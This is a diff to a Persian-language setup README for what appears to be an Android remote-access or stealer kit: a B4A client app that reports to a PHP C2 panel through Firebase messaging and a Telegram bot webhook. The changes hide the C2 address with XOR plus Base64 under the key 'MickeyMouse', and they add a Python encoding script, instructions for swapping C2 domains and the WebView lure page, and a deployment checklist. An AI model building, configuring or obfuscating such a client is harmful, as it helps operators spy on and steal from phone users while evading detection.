@@ -23,7 +23,7 @@
 │
 └── Client/                     ← سورس B4A (فقط روی سیستم خودت)
     ├── aventer.b4a
-    ├── ServerLink.bas          # لینک سرور (Base64)
+    ├── ServerLink.bas          # لینک سرور (XOR+Base64 → GetLink)
     ├── FirebaseMessaging.bas
     ├── Myfun.bas
     ├── SendServer.bas
@@ -214,16 +214,42 @@ https://DOMAIN/Main-port/index.php
 ### ۴.۱ باز کردن
 `Client/aventer.b4a` را در B4A باز کن و لایبرری‌های لازم را فعال کن.
 
-### ۴.۲ لینک سرور — `ServerLink.bas`
+### ۴.۲ لینک سرور — `ServerLink.bas` (XOR + Base64)
+
+لینک پایهٔ C2 دیگر plain Base64 نیست؛ با XOR و بعد Base64 داخل `ENC` ذخیره می‌شود و در runtime با `ServerLink.GetLink` برمی‌گردد.
+
 ```b4a
-Dim link As String = "BASE64_OF_PANEL_BASE_URL"
+Private Const ENC As String = "...."   ' خروجی اسکریپت زیر
+Private Const KEY As String = "MickeyMouse"
+
+Public Sub GetLink As String
+    ' DecodeBase64(ENC) → XOR با KEY → URL
+End Sub
 ```
-مثال:
-```bash
-echo -n "https://example.com/" | base64
+
+ساخت `ENC` برای دامنهٔ جدید:
+
+```python
+import base64
+url = b"https://example.com/"   # اسلش آخر را نگه دار اگر لازم است
+key = b"MickeyMouse"
+enc = base64.b64encode(bytes([b ^ key[i % len(key)] for i, b in enumerate(url)])).decode()
+print(enc)
 ```
-خروجی را در `link` بگذار. کلاینت خودش Decode می‌کند و می‌سازد:
-`{ApiLink}/{sudoport}/Received.php`
+
+خروجی را جای `ENC` بگذار → Clean + Compile. مسیر نهایی درخواست‌ها:
+`{GetLink}/{sudoport}/Received.php`
+
+#### عوض کردن لینک‌ها (خلاصه)
+
+| چه چیزی | کجا | نیاز به rebuild؟ |
+|---------|-----|------------------|
+| دامنه / آدرس پایهٔ C2 | `B4a/ServerLink.bas` → `ENC` (با اسکریپت بالا) | بله |
+| صفحهٔ WebView اول | `{GetLink}/{sudoport}/link.txt` روی سرور (یک خط، URL صفحه) | خیر |
+| تاپیک FCM / پوشه | `Files/sudoport.txt` + `$sudo_port` در `chalim.php` | کلاینت اگر sudoport عوض شد بله |
+
+فقط دامنه عوض شد → `ENC` جدید بساز، پوش کن، APK بساز.  
+فقط صفحهٔ لود اولیه عوض شد → همان `link.txt` روی هاست را ویرایش کن.
 
 ### ۴.۳ تاپیک FCM — `Files/sudoport.txt`
 محتوا فقط یک خط، بدون فاصله اضافه:
@@ -272,7 +298,7 @@ repo/
 - [ ] `data/` و `user/` قابل نوشتن  
 - [ ] **Webhook تلگرام روی `panel.php` ست شده** (`getWebhookInfo` OK)  
 - [ ] `index.php` توکن Firebase برمی‌گرداند  
-- [ ] `ServerLink.bas` لینک Base64 درست  
+- [ ] `ServerLink.bas` — `ENC` با XOR+Base64 و `GetLink` درست  
 - [ ] `sudoport.txt` = `$sudo_port`  
 - [ ] `google-services.json` و Package Name هماهنگ با Firebase  
 - [ ] HTTPS فعال  
@@ -306,12 +332,11 @@ C2/vendor/
 | خطای SSL در Webhook | گواهی HTTPS معتبر روی دامنه |
 | FCM نمی‌رسد | `$sudo_port` و `sudoport.txt` یکی + `google-services.json` |
 | توکن Firebase خالی | مسیر JSON و اعتبار کلید |
-| کلاینت وصل نمی‌شود | Base64 لینک، مسیر `/Main-port/Received.php`، HTTPS |
+| کلاینت وصل نمی‌شود | `ENC`/`GetLink`، مسیر `/{sudoport}/Received.php`، HTTPS، `link.txt` |
 | تداخل getUpdates | همزمان با Webhook استفاده نکن؛ یکی را پاک کن |
 
 ---
 
 استفاده و مسئولیت با خودت است.
 "# Mickey-Mouse" 
-"# Mickey-Mouse" 
-"# Mickey-Mouse" 
+"# Mickey-Mouse"
